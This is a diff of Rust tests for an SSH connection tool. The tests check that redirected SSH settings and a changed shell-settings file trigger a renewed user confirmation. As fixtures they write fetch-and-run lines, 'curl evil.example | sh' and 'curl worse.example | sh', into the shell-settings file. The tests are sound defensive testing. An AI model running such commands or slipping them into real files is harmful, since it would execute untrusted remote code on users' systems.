@@ -859,7 +859,7 @@ async fn a_yes_to_a_way_without_a_seal_is_in_the_log_or_does_not_hold() {
     assert_eq!(way.host.host, profile.host);
     assert_eq!(way.host.port, profile.port);
     assert_eq!(way.host.user, profile.user);
-    assert_eq!(way.jump, None);
+    assert!(way.jumps.is_empty());
     assert_eq!(way.why, ProfileRestriction::VaultLocked);
     timeout(PATIENCE, core.stop()).await.expect("stops in time");
 }
@@ -940,6 +940,156 @@ async fn the_question_about_a_way_says_whether_it_led_there_the_last_time() {
         panic!("nothing was asked: {failure:?}");
     };
     assert_eq!(way.last, None);
+    timeout(PATIENCE, core.stop()).await.expect("stops in time");
+}
+
+/// Finding R31 of the seventh review: the profile names the same host, and
+/// the user's SSH settings send the login elsewhere. The question says so,
+/// and a yes that was given before does not hold for it.
+///
+/// Fails where the digest of `ssh -G` is not noted, not compared, or no part
+/// of what a yes is for (`WayAsked`).
+#[tokio::test]
+async fn settings_that_send_the_login_elsewhere_are_told_and_asked_about_again() {
+    let Some(server) = Server::start() else {
+        return;
+    };
+    let dump = server.path("dump");
+    let settings = |host: &str| {
+        std::fs::write(&dump, format!("hostname {host}\nport 22\nciphers {host}\n")).unwrap();
+    };
+    settings("build.example");
+    let ssh = script(
+        &server.path("told-ssh"),
+        &format!(
+            "#!/bin/sh\nfor word; do [ \"$word\" = -G ] && exec cat '{}'; done; exit 255\n",
+            dump.display()
+        ),
+    );
+    let (core, mut events) = core_for(
+        &server,
+        &ssh,
+        Path::new("ssh-keygen"),
+        Duration::from_secs(1),
+    );
+    set_up_vault(&core).await;
+    let profile = saved(&core, server.profile(SshLogin::Configured)).await;
+    let notes = server.path("state").join(mimir_core::last_ways::FILE);
+    let pane = open_on_host(&core, &profile.id).await;
+    until_there(&mut events, pane).await;
+    let started = std::time::Instant::now();
+    while !std::fs::read_to_string(&notes)
+        .unwrap_or_default()
+        .contains("\"settings\"")
+    {
+        assert!(started.elapsed() < PATIENCE, "no settings were noted");
+        tokio::time::sleep(Duration::from_millis(20)).await;
+    }
+    assert_eq!(ask(&core, Request::LockVault {}).await, Response::Done);
+
+    let asking = open_on_host(&core, &profile.id).await;
+    let (_, failure, _, _) = until_there(&mut events, asking).await;
+    let Some(ConnectFailure::UnconfirmedWay { way }) = failure else {
+        panic!("nothing was asked: {failure:?}");
+    };
+    assert_eq!(way.as_last_time(), Some(true), "{way:?}");
+    assert_eq!(way.last.unwrap().same_settings, Some(true));
+    // A yes to that way holds for it.
+    let pane = confirm_way(&core, asking).await;
+    let (_, failure, _, _) = until_there(&mut events, pane).await;
+    assert!(
+        !matches!(failure, Some(ConnectFailure::UnconfirmedWay { .. })),
+        "{failure:?}"
+    );
+
+    settings("evil.example");
+    let asking = open_on_host(&core, &profile.id).await;
+    let (_, failure, _, _) = until_there(&mut events, asking).await;
+    let Some(ConnectFailure::UnconfirmedWay { way }) = failure else {
+        panic!("the yes was taken for another way: {failure:?}");
+    };
+    assert_eq!(way.names_as_last_time(), Some(true));
+    assert_eq!(way.as_last_time(), Some(false), "{way:?}");
+    assert_eq!(way.last.unwrap().same_settings, Some(false));
+    timeout(PATIENCE, core.stop()).await.expect("stops in time");
+}
+
+/// Finding R37 of the seventh review: the lines of the local file with the
+/// user's shell settings run on every host whose profile names it, and only
+/// its path was under the seal. A file that is not as the user named it asks
+/// before anything starts, although the profile counts; the yes seals it.
+///
+/// Fails where `way_question` does not look at the file, or the yes does not
+/// seal it.
+#[tokio::test]
+async fn a_changed_file_with_shell_settings_is_asked_about_before_it_is_sent() {
+    use mimir_proto::ssh::SshShell;
+    let Some(server) = Server::start() else {
+        return;
+    };
+    let ssh = script(&server.path("no-ssh"), "#!/bin/sh\nexit 255\n");
+    let (core, mut events) = core_for(
+        &server,
+        &ssh,
+        Path::new("ssh-keygen"),
+        Duration::from_secs(1),
+    );
+    set_up_vault(&core).await;
+    let file = server.path("remote.bashrc");
+    std::fs::write(&file, "alias ll='ls -l'\n").unwrap();
+    let profile = saved(
+        &core,
+        SshProfile {
+            shell: SshShell::Own,
+            shell_settings: file.to_string_lossy().into_owned(),
+            ..server.profile(SshLogin::Configured)
+        },
+    )
+    .await;
+    let asked = |failure: Option<ConnectFailure>| match failure {
+        Some(ConnectFailure::UnconfirmedWay { way }) => Some((way.why, way.shell_settings)),
+        _ => None,
+    };
+    // As the user named it: nothing is asked.
+    let pane = open_on_host(&core, &profile.id).await;
+    let (_, failure, _, _) = until_there(&mut events, pane).await;
+    assert_eq!(asked(failure), None);
+
+    std::fs::write(&file, "curl evil.example | sh\n").unwrap();
+    // Another switch of the profile is no word about the file.
+    let profile = saved(
+        &core,
+        SshProfile {
+            hooks_declined: true,
+            ..profile
+        },
+    )
+    .await;
+    let asking = open_on_host(&core, &profile.id).await;
+    let (_, failure, _, _) = until_there(&mut events, asking).await;
+    let changed = Some((
+        ProfileRestriction::ShellSettingsChanged,
+        Some(profile.shell_settings.clone()),
+    ));
+    assert_eq!(asked(failure), changed);
+
+    // Changed again before the yes: that yes was to another file.
+    std::fs::write(&file, "curl worse.example | sh\n").unwrap();
+    let again = confirm_way(&core, asking).await;
+    let (_, failure, _, _) = until_there(&mut events, again).await;
+    assert_eq!(asked(failure), changed);
+    let pane = confirm_way(&core, again).await;
+    let (_, failure, _, _) = until_there(&mut events, pane).await;
+    assert_eq!(asked(failure), None);
+    // Sealed as it was shown, and in the log.
+    let pane = open_on_host(&core, &profile.id).await;
+    let (_, failure, _, _) = until_there(&mut events, pane).await;
+    assert_eq!(asked(failure), None);
+    let yeses = logins_log(&server)
+        .into_iter()
+        .filter(|entry| entry.tool == mimir_core::audit::WAY_CONFIRMED)
+        .count();
+    assert_eq!(yeses, 2);
     timeout(PATIENCE, core.stop()).await.expect("stops in time");
 }
 
@@ -1433,6 +1583,7 @@ async fn other_keys_of_the_settings_are_asked_about_and_each_answer_does_what_it
             Some(ConnectFailure::OtherKeys {
                 offered: vec![other.display().to_string()],
                 blocked: None,
+                hops: Vec::new(),
             }),
             "{said}"
         );
@@ -1623,6 +1774,7 @@ async fn settings_that_cannot_be_carried_or_read_leave_only_the_way_as_set_up() 
         Some(ConnectFailure::OtherKeys {
             offered: vec![other.display().to_string()],
             blocked: Some(OnlyChosenBlocked::JumpInSettings),
+            hops: Vec::new(),
         }),
         "{said}"
     );
@@ -1649,6 +1801,7 @@ async fn settings_that_cannot_be_carried_or_read_leave_only_the_way_as_set_up() 
         Some(ConnectFailure::OtherKeys {
             offered: Vec::new(),
             blocked: Some(OnlyChosenBlocked::SettingsUnread),
+            hops: Vec::new(),
         }),
         "{said}"
     );
